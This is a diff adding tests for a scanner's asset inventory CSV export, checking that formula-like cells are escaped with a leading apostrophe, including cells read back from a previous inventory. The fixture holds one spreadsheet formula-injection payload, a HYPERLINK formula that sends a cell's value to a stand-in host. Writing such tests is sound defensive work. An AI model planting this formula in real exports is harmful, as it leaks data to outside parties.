@@ -1,5 +1,7 @@
+import csv
+
 from .base import ModuleTestBase
-from bbot.test.worker import HTTPSERVER_SSL_HOSTPORT, HTTPSERVER_SSL_PORT
+from bbot.test.worker import HTTPSERVER_SSL_HOSTPORT, HTTPSERVER_SSL_PORT, HTTPSERVER_URL
 
 
 class TestAsset_Inventory(ModuleTestBase):
@@ -97,3 +99,54 @@ class TestAsset_InventoryRecheck(TestAsset_Inventory):
         with open(filename) as f:
             content = f.read()
             assert "www.bbottest.notreal,,,127.0.0.1" in content
+
+
+class TestAsset_InventoryFormulaCells(ModuleTestBase):
+    """A cell that a spreadsheet would run as a formula is written with a leading ' so it opens as text."""
+
+    module_name = "asset_inventory"
+    targets = [HTTPSERVER_URL]
+    scan_name = "asset_inventory_formula_cells"
+    modules_overrides = ["asset_inventory", "http"]
+
+    title = '=HYPERLINK("https://example.com/?h="&A2,"details")'
+
+    async def setup_before_prep(self, module_test):
+        module_test.set_expect_requests(
+            expect_args={"uri": "/"},
+            respond_args={"response_data": f"<html><head><title>{self.title}</title></head></html>"},
+        )
+
+    def inventory_rows(self, module_test):
+        with open(module_test.scan.home / "asset-inventory.csv", newline="") as f:
+            return list(csv.DictReader(f))
+
+    def check(self, module_test, events):
+        titles = [row["HTTP Title"] for row in self.inventory_rows(module_test) if row["HTTP Title"]]
+        assert titles == [f"'{self.title}"]
+
+
+class TestAsset_InventoryFormulaCellsPrevious(TestAsset_InventoryFormulaCells):
+    """Cells read back from a previous inventory are held without the leading ' and written with exactly one."""
+
+    scan_name = "asset_inventory_formula_cells_previous"
+    config_overrides = {"modules": {"asset_inventory": {"use_previous": True}}}
+
+    previous_host = "previous.bbottest.notreal"
+
+    async def setup_before_prep(self, module_test):
+        await super().setup_before_prep(module_test)
+        # a previous inventory with one cell an earlier scan escaped and one typed in by hand
+        scan_home = module_test.scan.home
+        scan_home.mkdir(parents=True, exist_ok=True)
+        with open(scan_home / "asset-inventory.csv", "w", newline="") as f:
+            writer = csv.writer(f)
+            writer.writerow(["Host", "Owner", "Team"])
+            writer.writerow([self.previous_host, "'@owner", "@team"])
+
+    def check(self, module_test, events):
+        super().check(module_test, events)
+        (row,) = [row for row in self.inventory_rows(module_test) if row["Host"] == self.previous_host]
+        assert (row["Owner"], row["Team"]) == ("'@owner", "'@team")
+        (asset,) = [asset for asset in module_test.module.assets.values() if asset.host == self.previous_host]
+        assert asset.custom_fields == {"Owner": "@owner", "Team": "@team"}
